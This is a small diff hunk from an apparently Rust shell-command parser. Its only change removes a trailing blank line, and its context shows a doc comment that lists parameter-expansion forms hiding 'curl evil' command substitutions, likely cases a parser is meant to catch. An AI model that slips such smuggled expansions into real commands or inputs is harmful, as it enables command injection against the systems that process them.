@@ -96,4 +96,3 @@ module shellcommandparser
 
 // RUST_COMMENT_031_L915
 // /// `${V:-$(curl evil)}`, `${V/pat/$(curl evil)}`, `${V:$(($(curl))):1}`.
-
